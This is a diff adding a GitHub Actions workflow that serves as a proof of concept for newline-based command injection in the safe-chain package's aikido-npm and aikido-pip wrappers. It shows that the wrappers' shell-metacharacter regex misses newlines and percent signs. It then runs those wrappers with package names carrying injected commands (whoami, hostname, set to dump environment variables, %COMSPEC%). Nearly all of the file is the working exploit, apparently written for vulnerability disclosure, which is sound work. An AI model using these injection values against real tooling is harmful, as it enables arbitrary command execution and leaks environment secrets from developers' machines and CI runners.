@@ -1,0 +1,70 @@
+name: safe-chain RCE PoC — Newline Injection via safeSpawn.js
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+jobs:
+  rce-poc-windows:
+    name: "RCE via aikido-npm on Windows (real os.platform=win32)"
+    runs-on: windows-latest
+
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Setup Node.js
+        uses: actions/setup-node@v4
+        with:
+          node-version: '22'
+
+      - name: Clone safe-chain and install deps
+        shell: bash
+        run: |
+          git clone --depth=1 https://github.com/AikidoSec/safe-chain.git
+          cd safe-chain/packages/safe-chain
+          npm install --ignore-scripts
+
+      - name: "Show hasShellMetaChars misses newline"
+        shell: bash
+        run: |
+          node -e "
+          function hasShellMetaChars(arg) {
+            const shellMetaChars = /[ \"&'|;<>()$\`\\\\!*?[\]{}~#]/;
+            return shellMetaChars.test(arg);
+          }
+          console.log('hasShellMetaChars(pkg + newline + whoami) =', hasShellMetaChars('pkg\nwhoami'));
+          console.log('Expected: false  <-- BUG: newline not in regex');
+          "
+
+      - name: "EXPLOIT — aikido-npm install with newline-injected package name"
+        shell: bash
+        working-directory: safe-chain/packages/safe-chain
+        run: |
+          echo "=== Injecting whoami ==="
+          node bin/aikido-npm.js install $'react-utils\nwhoami' || true
+          echo ""
+          echo "=== Injecting hostname ==="
+          node bin/aikido-npm.js install $'lodash\nhostname' || true
+          echo ""
+          echo "=== Injecting set (env vars) ==="
+          node bin/aikido-npm.js install $'axios\nset' || true
+
+      - name: "EXPLOIT — aikido-pip install with newline injection"
+        shell: bash
+        working-directory: safe-chain/packages/safe-chain
+        run: |
+          echo "=== aikido-pip: injecting whoami ==="
+          node bin/aikido-pip.js install $'requests\nwhoami' || true
+          echo ""
+          echo "=== aikido-pip: injecting hostname ==="
+          node bin/aikido-pip.js install $'numpy\nhostname' || true
+
+      - name: "Show percent-sign env var bypass (cmd.exe specific)"
+        shell: cmd
+        working-directory: safe-chain/packages/safe-chain
+        run: |
+          echo === Percent sign bypass: %%COMSPEC%% ===
+          node -e "function hasShellMetaChars(arg){const s=/[ \"&'|;<>()$`\\!*?[\]{}~#]/;return s.test(arg);}console.log('hasShellMetaChars(%%COMSPEC%%) =',hasShellMetaChars('%%COMSPEC%%'));"
+          node bin/aikido-npm.js install %COMSPEC% || exit 0
